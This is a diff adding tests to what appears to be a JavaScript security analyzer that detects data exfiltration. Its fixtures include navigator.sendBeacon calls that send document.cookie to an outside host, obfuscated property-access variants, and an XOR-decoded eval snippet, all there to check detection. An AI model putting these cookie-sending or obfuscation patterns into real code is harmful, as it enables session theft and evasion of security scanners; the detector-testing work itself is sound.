@@ -79,6 +79,38 @@ test('data exfiltration distinguishes local document bindings from browser cooki
   }
 });
 
+test('sendBeacon findings require the browser navigator rather than a same-named local method', () => {
+  const payload = '"https://metrics.example.test/", document.cookie';
+  for (const source of [
+    `const recorder = { sendBeacon(_label, value) { return value; } }; recorder.sendBeacon(${payload});`,
+    `function record(navigator) { navigator.sendBeacon(${payload}); }`,
+    `const navigator = { sendBeacon() {} }; navigator.sendBeacon(${payload});`,
+    `function record(window) { window.navigator.sendBeacon(${payload}); }`,
+    `const record = function navigator() { navigator.sendBeacon(${payload}); };`,
+    `class Recorder { #navigator; record() { window.#navigator.sendBeacon(${payload}); } }`,
+    `const nav = navigator; function record(nav) { nav.sendBeacon(${payload}); }`,
+    `let nav = navigator; nav = recorder; nav.sendBeacon(${payload});`,
+    `nav.sendBeacon(${payload}); const nav = navigator;`,
+  ]) {
+    const findings = ids(source);
+    assert.ok(!findings.includes('data-exfiltration'), source);
+    assert.ok(!findings.includes('network-request'), source);
+  }
+
+  for (const source of [
+    `navigator.sendBeacon(${payload}); function record(navigator) { navigator.sendBeacon(${payload}); }`,
+    `window['navi' + 'gator']['send' + 'Beacon'](${payload});`,
+    `const nav = globalThis.navigator; const receiver = nav; receiver.sendBeacon(${payload});`,
+    `const navigator = self.navigator; navigator.sendBeacon(${payload});`,
+    `function configure(window) { window.navigator = {}; } navigator.sendBeacon(${payload});`,
+  ]) {
+    const { findings } = analyze(source);
+    for (const id of ['data-exfiltration', 'network-request']) {
+      assert.equal(findings.find((finding) => finding.id === id)?.evidence.occurrences.length, 1, source);
+    }
+  }
+});
+
 test('code that could not be read lowers the confidence when a table of functions hides the call', () => {
   const body = (call, xor) => `var k=location.hostname,s="abcdefgh",o="";for(var i=0;i<s.length;i++){o+=String.fromCharCode(${xor});}${call};`;
   const plain = analyze(body('eval(o)', 's.charCodeAt(i)^k.charCodeAt(i%k.length)'));
